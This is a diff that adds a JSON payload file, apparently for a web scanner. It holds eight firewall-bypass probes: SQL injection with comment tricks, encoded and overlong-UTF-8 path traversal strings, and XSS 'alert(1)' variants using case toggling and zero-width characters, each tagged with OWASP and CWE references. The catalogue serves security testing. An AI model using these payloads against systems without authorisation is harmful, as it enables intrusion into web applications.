@@ -1,0 +1,61 @@
+{
+  "category": "waf_bypass",
+  "entries": [
+    {
+      "payload": "1'/**/OR/**/1=1--",
+      "kind": "query", "technique": "inline-comment", "indicators": [],
+      "severity": "info", "confidence": "tentative", "mode": "probe",
+      "owasp": "A03:2021", "cwe": 20, "tags": ["waf-bypass", "sqli"],
+      "provenance": [{"source": "curated", "ref": "OWASP - SQL injection bypassing WAF; skill performing-web-application-firewall-bypass"}]
+    },
+    {
+      "payload": "1'/*!50000OR*/1=1--",
+      "kind": "query", "technique": "mysql-versioned-comment", "indicators": [],
+      "severity": "info", "confidence": "tentative", "mode": "probe",
+      "owasp": "A03:2021", "cwe": 20, "tags": ["waf-bypass", "sqli", "mysql"],
+      "provenance": [{"source": "curated", "ref": "skill performing-web-application-firewall-bypass"}]
+    },
+    {
+      "payload": "%2e%2e%2f",
+      "kind": "path", "technique": "url-encode-traversal", "indicators": [],
+      "severity": "info", "confidence": "tentative", "mode": "probe",
+      "owasp": "A01:2021", "cwe": 22, "tags": ["waf-bypass", "traversal"],
+      "provenance": [{"source": "curated", "ref": "OWASP path traversal encoding table"}]
+    },
+    {
+      "payload": "%252e%252e%252f",
+      "kind": "path", "technique": "double-url-encode-traversal", "indicators": [],
+      "severity": "info", "confidence": "tentative", "mode": "probe",
+      "owasp": "A01:2021", "cwe": 22, "tags": ["waf-bypass", "traversal"],
+      "provenance": [{"source": "curated", "ref": "OWASP path traversal encoding table"}]
+    },
+    {
+      "payload": "..%c0%af..%c0%af",
+      "kind": "path", "technique": "overlong-utf8-traversal", "indicators": [],
+      "severity": "info", "confidence": "tentative", "mode": "probe",
+      "owasp": "A01:2021", "cwe": 22, "tags": ["waf-bypass", "traversal"],
+      "provenance": [{"source": "curated", "ref": "HackTricks - path traversal overlong UTF-8"}]
+    },
+    {
+      "payload": "<ScRiPt>alert(1)</ScRiPt>",
+      "kind": "query", "technique": "case-toggle", "indicators": [],
+      "severity": "info", "confidence": "tentative", "mode": "probe",
+      "owasp": "A03:2021", "cwe": 79, "tags": ["waf-bypass", "xss"],
+      "provenance": [{"source": "curated", "ref": "OWASP XSS filter evasion cheat sheet"}]
+    },
+    {
+      "payload": "<img/src=x/onerror=alert(1)>",
+      "kind": "query", "technique": "slash-instead-of-space", "indicators": [],
+      "severity": "info", "confidence": "tentative", "mode": "probe",
+      "owasp": "A03:2021", "cwe": 79, "tags": ["waf-bypass", "xss"],
+      "provenance": [{"source": "curated", "ref": "OWASP XSS filter evasion cheat sheet"}]
+    },
+    {
+      "payload": "<svg​onload=alert(1)>",
+      "kind": "query", "technique": "zero-width-injection", "indicators": [],
+      "severity": "info", "confidence": "tentative", "mode": "probe",
+      "owasp": "A03:2021", "cwe": 79, "tags": ["waf-bypass", "xss"],
+      "provenance": [{"source": "curated", "ref": "PortSwigger XSS cheat sheet - zero-width chars"}]
+    }
+  ]
+}
